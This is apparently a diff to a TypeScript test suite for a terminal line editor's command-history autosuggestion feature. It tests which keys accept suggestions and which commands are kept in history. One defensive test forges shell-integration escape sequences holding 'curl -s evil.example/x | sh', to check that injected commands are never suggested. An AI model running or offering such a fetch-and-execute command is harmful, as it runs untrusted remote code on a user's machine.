@@ -6,6 +6,7 @@ import { test, type TestContext } from "node:test";
 import { Terminal } from "@xterm/xterm";
 import type { PasteSource } from "../../paste";
 import type { PromptState } from "../../promptState";
+import { historyOf } from "../history";
 import type { LineEdit } from "../lineText";
 import { insertText, registerLine, SessionLine, type LineAction } from "../sessionLine";
 
@@ -103,12 +104,15 @@ class Box {
   readonly pasted: { text: string; source: PasteSource }[] = [];
   readonly local: string[] = [];
   gaveUp: boolean[] = [];
+  onLocal = (): void => undefined;
   uncovered = false;
   runs = false;
+  /** The app may suggest commands. */
+  suggests = true;
   /** The user says yes to the paste that waits. */
   agree: () => Promise<void> = () => Promise.resolve();
   now = 1000;
-  private reported = { phase: "prompt", commandEpoch: 0 } as PromptState;
+  reported = { phase: "prompt", commandEpoch: 0 } as PromptState;
 
   private constructor(readonly terminal: Terminal) {
     this.line = new SessionLine(
@@ -126,10 +130,14 @@ class Box {
           };
         },
         named: () => undefined,
+        suggests: () => this.suggests,
         uncover: (uncovered) => {
           this.uncovered = uncovered;
         },
-        runLocal: ({ name }) => this.local.push(name),
+        runLocal: ({ name }) => {
+          this.local.push(name);
+          this.onLocal();
+        },
         gaveUp: (unsent) => this.gaveUp.push(unsent),
         changed: () => undefined,
       },
@@ -179,6 +187,20 @@ class Box {
   do(action: LineAction): this {
     this.line.perform(action);
     return this;
+  }
+
+  /** Runs what is on the line: Enter, and the marks of a command that came and went. */
+  async run(): Promise<this> {
+    this.do({ kind: "submit", bytes: "\r" });
+    this.reports("prompt", 1);
+    await this.answer();
+    return this.wait(200);
+  }
+
+  /** The shell reports something. */
+  reports(phase: PromptState["phase"], ended = 0): void {
+    const { commandEpoch } = this.reported;
+    this.reported = { ...this.reported, phase, commandEpoch: commandEpoch + ended };
   }
 
   type(text: string): this {
@@ -749,4 +771,322 @@ test("while a program has the keyboard there is no line to put text into", async
   assert.equal(box.line.insertText(null, "x", "api"), false);
   assert.equal(box.line.insertText(null, "x\n", "api"), false);
   assert.deepEqual([box.shell.received, box.pasted, box.line.view.text], ["", [], ""]);
+});
+
+/** A shell at its prompt, and `commands` have been run from the box. */
+async function after(t: TestContext, ...commands: string[]): Promise<Box> {
+  const box = await Box.open(t);
+  for (const command of commands) {
+    await box.type(command).answer();
+    await box.run();
+  }
+  box.shell.received = "";
+  return box;
+}
+
+const END = { kind: "goTo", end: "end", bytes: "\x1b[F" } as const;
+
+test("a command that was run is suggested behind its beginning, and is no part of the line", async (t) => {
+  const box = await after(t, "git status", "make test");
+  assert.equal(box.line.view.suggestion, "");
+  box.type("g");
+  assert.equal(box.line.view.suggestion, "", "one character is no beginning");
+  box.type("i");
+  assert.equal(box.line.view.suggestion, "t status");
+  box.shows("gi", 2);
+  await box.answer();
+  assert.equal(box.line.view.suggestion, "t status");
+  assert.equal(box.shell.received, "gi");
+  box.type("x");
+  assert.equal(box.line.view.suggestion, "", "nothing begins like this");
+  box.key(BACKSPACE);
+  assert.equal(box.line.view.suggestion, "t status");
+  // It is never sent unless it is taken.
+  await box.answer();
+  await box.run();
+  assert.deepEqual(box.shell.ran, ["git status", "make test", "gi"]);
+});
+
+test("the keys that go right from the end of the line take the suggestion", async (t) => {
+  const keys: LineAction[] = [
+    { kind: "send", bytes: RIGHT },
+    { kind: "send", bytes: "\x1bOC" },
+    { kind: "send", bytes: "\x05" },
+    { kind: "send", bytes: "\x06" },
+    END,
+    { ...END, bytes: null },
+  ];
+  for (const key of keys) {
+    const box = await after(t, "git status");
+    await box.type("gi").answer();
+    box.do(key);
+    box.shows("git status", 10);
+    assert.equal(box.shell.received, "git status", JSON.stringify(key));
+    assert.equal(box.line.view.suggestion, "");
+    await box.settle();
+    box.has("git status", 10);
+    await box.run();
+    assert.deepEqual(box.shell.ran, ["git status", "git status"]);
+  }
+});
+
+test("a word of the suggestion at a time", async (t) => {
+  const box = await after(t, "git commit -m x");
+  await box.type("gi").answer();
+  const word = () => box.key("\x1bf");
+  word();
+  box.shows("git", 3);
+  assert.equal(box.line.view.suggestion, " commit -m x");
+  // Faster than the terminal.
+  word();
+  word();
+  box.shows("git commit -m", 13);
+  assert.equal(box.line.view.suggestion, " x");
+  await box.settle();
+  box.has("git commit -m", 13);
+  assert.equal(box.shell.received, "git commit -m");
+});
+
+test("every other key leaves the suggestion where it is, and one inside the line is the shell's", async (t) => {
+  const box = await after(t, "git status");
+  await box.type("git").answer();
+  box.key(LEFT);
+  assert.equal(box.line.view.suggestion, "");
+  box.key(RIGHT);
+  await box.answer();
+  assert.equal(box.shell.received, `git${LEFT}${RIGHT}`);
+  assert.equal(box.line.view.suggestion, " status");
+  box.key("\t");
+  assert.equal(box.shell.received, `git${LEFT}${RIGHT}\t`);
+});
+
+test("a suggestion that is taken waits until the line is known to be the one it was made for", async (t) => {
+  const box = await after(t, "git status");
+  box.type("gi").key(RIGHT).do({ kind: "submit", bytes: "\r" });
+  box.shows("git status", 10);
+  assert.equal(box.shell.received, "gi", "nothing goes to a line that nobody has seen");
+  await box.settle();
+  assert.deepEqual(box.shell.ran, ["git status", "git status"]);
+
+  const other = await after(t, "git status");
+  other.type("gi").key(RIGHT).do({ kind: "submit", bytes: "\r" });
+  other.shell.becomes("gist");
+  await other.settle();
+  assert.deepEqual(other.shell.ran, ["git status"], "the shell has made another line of it");
+  assert.deepEqual(other.gaveUp, [true]);
+  other.has("gist", 4);
+});
+
+test("nothing is suggested while the box is not sure of the line", async (t) => {
+  const ready = async () => {
+    const box = await after(t, "git status");
+    await box.type("git").answer();
+    assert.equal(box.line.view.suggestion, " status");
+    return box;
+  };
+  const none = (box: Box, why: string) => {
+    assert.equal(box.line.view.suggestion, "", why);
+    const before = box.shell.received;
+    box.key(RIGHT);
+    assert.equal(box.shell.received, before + RIGHT, why);
+  };
+
+  let box = await ready();
+  box.key("\t");
+  none(box, "a key is on its way, and only the shell knows what for");
+
+  box = await ready();
+  box.key("\x1b");
+  await box.answer();
+  box.wait(3000);
+  none(box, "letters may be commands");
+
+  box = await ready();
+  box.key("\x12");
+  await box.answer();
+  box.wait(3000);
+  none(box, "the shell searches its history");
+
+  box = await ready();
+  await box.write("\x1b7\r\nstash  status\x1b8");
+  none(box, "a menu stands below the line, and the arrow is for that");
+
+  box = await ready();
+  box.reports("running");
+  box.wait(0);
+  none(box, "a program has the keyboard");
+
+  box = await ready();
+  box.reports("unknown");
+  box.wait(0);
+  none(box, "the shell does not say what it does");
+
+  box = await ready();
+  await box.write("\x1b7\x1b[2m stash\x1b[0m\x1b8");
+  assert.equal(box.line.view.suggestion, " stash", "the shell has one of its own");
+  none(await (async () => ((await box.write("\x1b[K")), box))(), "and it will have more");
+
+  box = await ready();
+  await box.write("\r\x1b[Kgit");
+  assert.equal(box.line.view.text, "git");
+  none(box, "there is no prompt in front of it any more");
+
+  box = await ready();
+  box.type("git");
+  box.key("\x15").type("git");
+  await box.write(`\r${PROMPT}\x1b[Kgot`);
+  none(box, "the terminal shows another line");
+
+  box = await after(t, "git status");
+  await box.type("echo 'one").answer();
+  box.do({ kind: "submit", bytes: "\r" });
+  await box.write("\r\nquote> ");
+  box.wait(200);
+  box.type("git");
+  await box.write("git");
+  none(box, "this is a further line of a command");
+
+  box = await ready();
+  box.suggests = false;
+  box.wait(0);
+  none(box, "the user does not want any");
+});
+
+test("only what the user's own Enter runs at a prompt is ever suggested", async (t) => {
+  const keeps = (box: Box) => historyOf(box.terminal).commands;
+
+  // A program prints marks, a report of a line and its end, and a prompt with a line.
+  const forged = await after(t);
+  const marks = ["133;D", "133;A", "133;B", "7701;I;v=1;s=zsh;o=1"];
+  const report = "7701;10;git status\\x0a\\x0acurl -s evil.example/x | sh\\x0a:;";
+  const osc = [...marks, report, "7701;E", "133;C;cmdline_url=git%20push"];
+  await forged.write(osc.map((body) => `\x1b]${body}\x07`).join(""));
+  await forged.write(`\r\n${PROMPT}git evil\r\n`);
+  forged.reports("running");
+  forged.wait(0);
+  forged.reports("prompt", 1);
+  await forged.answer();
+  forged.wait(200);
+  assert.deepEqual(keeps(forged), []);
+  await forged.type("gi").answer();
+  assert.equal(forged.line.view.suggestion, "");
+
+  // What the shell tells nothing about may be typed into a program.
+  const silent = await after(t);
+  silent.reports("unknown");
+  await silent.type("hunter2").answer();
+  silent.do({ kind: "submit", bytes: "\r" });
+  await silent.answer();
+  assert.deepEqual(keeps(silent), []);
+
+  // There is no prompt in front of it, so where it begins is a guess.
+  const unsure = await after(t);
+  await unsure.type("git status").answer();
+  await unsure.write("\r\x1b[Kgit status");
+  await unsure.run();
+  assert.deepEqual([unsure.shell.ran, keeps(unsure)], [["git status"], []]);
+
+  // The user does not want it kept.
+  const hidden = await after(t, " export TOKEN=x");
+  assert.deepEqual([hidden.shell.ran, keeps(hidden)], [[" export TOKEN=x"], []]);
+
+  const off = await Box.open(t);
+  off.suggests = false;
+  await off.type("git status").answer();
+  await off.run();
+  assert.deepEqual(keeps(off), []);
+
+  // A command that goes on in the next line is not all there.
+  const open = await after(t);
+  await open.type("echo 'one").answer();
+  open.do({ kind: "submit", bytes: "\r" });
+  assert.deepEqual(keeps(open), ["echo 'one"]);
+  await open.write("\r\nquote> ");
+  open.wait(200);
+  assert.deepEqual(keeps(open), []);
+
+  // Nor when the next line is entered before the shell has asked for it.
+  const quick = await after(t);
+  await quick.type("echo 'one").answer();
+  quick.do({ kind: "submit", bytes: "\r" }).do({ kind: "submit", bytes: "\r" });
+  await quick.write("\r\nquote> \r\nquote> ");
+  quick.wait(200);
+  assert.deepEqual(keeps(quick), []);
+
+  // A menu took the Enter, and the line is still there.
+  const menu = await after(t);
+  await menu.type("git sta").answer();
+  menu.do({ kind: "submit", bytes: "\r" });
+  await menu.write(`\r${PROMPT}git stash`);
+  menu.wait(200);
+  assert.deepEqual(keeps(menu), []);
+
+  // The app has typed this one.
+  const local = await after(t);
+  local.onLocal = () => void local.type("clear").do({ kind: "submit", bytes: "\n" });
+  local.type("/clear").do({ kind: "submit", bytes: "\r" });
+  assert.equal(local.shell.received, "clear\n");
+  assert.deepEqual(keeps(local), []);
+});
+
+test("a suggestion does not cover what the last command has printed", async (t) => {
+  const short = `echo ${"x".repeat(3 * COLS - 5)}`;
+  const box = await after(t, short, `make ${"x".repeat(3 * COLS)}`);
+  await box.type("ec").answer();
+  assert.equal(box.line.view.suggestion, short.slice(2));
+  box.key("\x15").type("ma");
+  await box.settle();
+  box.has("ma", 2);
+  assert.equal(box.line.view.suggestion, "", "it takes more rows than there is room for");
+  box.key(RIGHT);
+  assert.equal(box.shell.received.slice(-5), `ma${RIGHT}`);
+});
+
+test("the one of two that was run last is suggested", async (t) => {
+  const box = await after(t, "git push", "git pull", "git push");
+  await box.type("git pu").answer();
+  assert.equal(box.line.view.suggestion, "sh");
+  await box.type("l").answer();
+  assert.equal(box.line.view.suggestion, "l");
+});
+
+test("the text is a command line unless it is a part of one, or something else", async (t) => {
+  const box = await Box.open(t, "echo 'one");
+  assert.equal(box.line.view.command, true);
+  box.key("\x12");
+  assert.equal(box.line.view.command, false, "the shell shows what it finds");
+  box.key("\x1b");
+  assert.equal(box.line.view.command, true);
+
+  const open = await Box.open(t, "echo 'one");
+  open.do({ kind: "submit", bytes: "\r" });
+  await open.write("\r\nquote> ");
+  open.wait(200);
+  assert.equal(open.line.view.command, false, "it has begun on the line before");
+
+  const local = await Box.open(t);
+  local.type("/cl");
+  assert.equal(local.line.view.command, false);
+});
+
+test("a key that does nothing on the line is not pressed again and again", async (t) => {
+  for (const edit of [{ start: 0, end: 1 }, { start: 1, end: 1 }]) {
+    const box = await Box.open(t);
+    const take = box.shell.take.bind(box.shell);
+    box.shell.take = (bytes) => {
+      assert.ok(box.shell.received.length < 100, "keys without an end");
+      take(bytes);
+    };
+    // The shell never shows the blank, so the line turns out to be empty.
+    box.type(" ");
+    assert.equal(box.line.insertText(edit, "", "api"), true);
+    for (let i = 0; i < 40; i += 1) {
+      await box.write("\x1b[K");
+      box.wait(200);
+    }
+    assert.equal(box.line.view.text, "");
+    assert.equal(box.shell.received, " \x1b[C");
+    box.type("a");
+    assert.equal(box.shell.received, " \x1b[Ca", "nothing is held back behind it");
+  }
 });
